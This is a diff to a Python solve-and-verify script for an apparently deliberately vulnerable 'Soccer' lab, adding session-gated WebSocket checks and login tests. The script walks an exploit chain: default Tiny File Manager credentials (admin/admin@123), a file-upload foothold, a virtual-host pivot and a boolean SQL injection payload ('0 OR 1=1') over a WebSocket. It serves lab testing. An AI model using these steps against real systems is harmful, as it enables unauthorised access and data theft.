@@ -38,9 +38,9 @@ def get(path, host='soccer-target:8080'):
     with client.open(req, timeout=20) as response:
         return response.status, response.read().decode('utf-8', 'replace')
 
-def post_form(path, data):
+def post_form(path, data, host='soccer-target:8080'):
     req = urllib.request.Request(BASE + path, data=urllib.parse.urlencode(data).encode(), headers={
-        'Content-Type': 'application/x-www-form-urlencoded', 'Host': 'soccer-target:8080'
+        'Content-Type': 'application/x-www-form-urlencoded', 'Host': host
     })
     with client.open(req, timeout=20) as response:
         return response.status, response.read().decode('utf-8', 'replace')
@@ -62,7 +62,7 @@ class WebSocketClient:
     """Minimal RFC 6455 client using Python stdlib; no external WebSocket package."""
     GUID = "258EAFA5-E914-47DA-95CA-C5AB0DC85B11"
 
-    def __init__(self, url, timeout=15):
+    def __init__(self, url, timeout=15, cookie=None):
         parsed = urllib.parse.urlsplit(url)
         if parsed.scheme != "ws" or not parsed.hostname or not parsed.port:
             raise ValueError("TARGET_WS must be a ws://host:port URL")
@@ -79,7 +79,7 @@ class WebSocketClient:
             "Upgrade: websocket\r\n"
             "Connection: Upgrade\r\n"
             f"Sec-WebSocket-Key: {key}\r\n"
-            "Sec-WebSocket-Version: 13\r\n\r\n"
+            f"Sec-WebSocket-Version: 13\r\n" + (f"Cookie: {cookie}\r\n" if cookie else "") + "\r\n"
         )
         self.sock.sendall(request.encode("ascii"))
         response = b""
@@ -188,6 +188,12 @@ assert 'CITY LEAGUE' in home and 'Tiny File Manager' not in home
 _, fm = get('/tiny/')
 assert 'Tiny File Manager' in fm and 'fm_usr' in fm
 
+try:
+    get('/player/check.html')
+    raise AssertionError('Public soccer host leaked supporter-only ticket UI')
+except urllib.error.HTTPError as err:
+    assert err.code == 404, err.code
+
 print('[2/9] Original Tiny File Manager vendor account')
 _, fm = post_form('/tiny/index.php', {'fm_usr': 'admin', 'fm_pwd': 'admin@123'})
 assert 'Logout' in fm or 'logout' in fm.lower() or 'uploads' in fm, fm[:700]
@@ -204,14 +210,29 @@ _, leaked = get('/tiny/uploads/' + name)
 assert 'soc-player.soccer.htb' in leaked and '127.0.0.1:3000' in leaked, leaked
 assert 'FLAG_FILE=ABSENT' in leaked and 'DB_SEED=UNREADABLE' in leaked and 'NODE_SOURCE=UNREADABLE' in leaked
 
-print('[5/9] HTTP vhost and ticket application')
-_, page = get('/check', host='soc-player.soccer.htb')
-assert 'Check a ticket' in page and 'new WebSocket' in page
+print('[5/9] HTTP vhost and MariaDB-backed supporter registration')
 _, second = get('/', host='soc-player.soccer.htb')
 assert 'Ticket Office' in second
+_, login_screen = get('/check', host='soc-player.soccer.htb')
+assert 'Supporter sign in' in login_screen and 'Check a ticket' not in login_screen
+fan = 'fan_' + uuid.uuid4().hex[:8]
+fan_password = 'strong-local-password'
+_, registered = post_form('/register', {'username':fan,'password':fan_password}, host='soc-player.soccer.htb')
+assert 'Check a ticket' in registered and 'new WebSocket' in registered
+_, profile = get('/api/me', host='soc-player.soccer.htb')
+assert json.loads(profile)['username'] == fan
+cookies = '; '.join(c.name + '=' + c.value for c in jar if c.name == 'soccer.sid')
+assert 'soccer.sid=' in cookies, 'No signed supporter session cookie'
+print('PASS: supporter account stored in MariaDB and HTTP session created')
 
-print('[6/9] Real WebSocket / MariaDB boolean oracle')
-ws = WebSocketClient(SOCKET, timeout=15)
+print('[6/9] Session-gated real WebSocket / MariaDB boolean oracle')
+try:
+    probe = WebSocketClient(SOCKET, timeout=15)
+    probe.close()
+    raise AssertionError('WebSocket allowed anonymous ticket checks')
+except ConnectionError as err:
+    assert '401' in str(err), str(err)
+ws = WebSocketClient(SOCKET, timeout=15, cookie=cookies)
 assert check(ws, '86881')
 assert not check(ws, '999999')
 assert check(ws, '0 OR 1=1')
@@ -238,4 +259,11 @@ try:
     raise AssertionError('Flag is publicly reachable')
 except urllib.error.HTTPError as err:
     assert err.code == 404
+_, signed_out = post_form('/logout', {}, host='soc-player.soccer.htb')
+assert 'Supporter sign in' in signed_out
+_, after_logout = get('/check', host='soc-player.soccer.htb')
+assert 'Supporter sign in' in after_logout and 'Check a ticket' not in after_logout
+_, logged_in = post_form('/login', {'username':fan,'password':fan_password}, host='soc-player.soccer.htb')
+assert 'Check a ticket' in logged_in, 'Persisted supporter login failed'
+print('PASS: real supporter logout and re-login with MariaDB account')
 print('PASS: upstream file manager -> PHP foothold -> vhost -> MariaDB WebSocket SQLi -> ' + found)
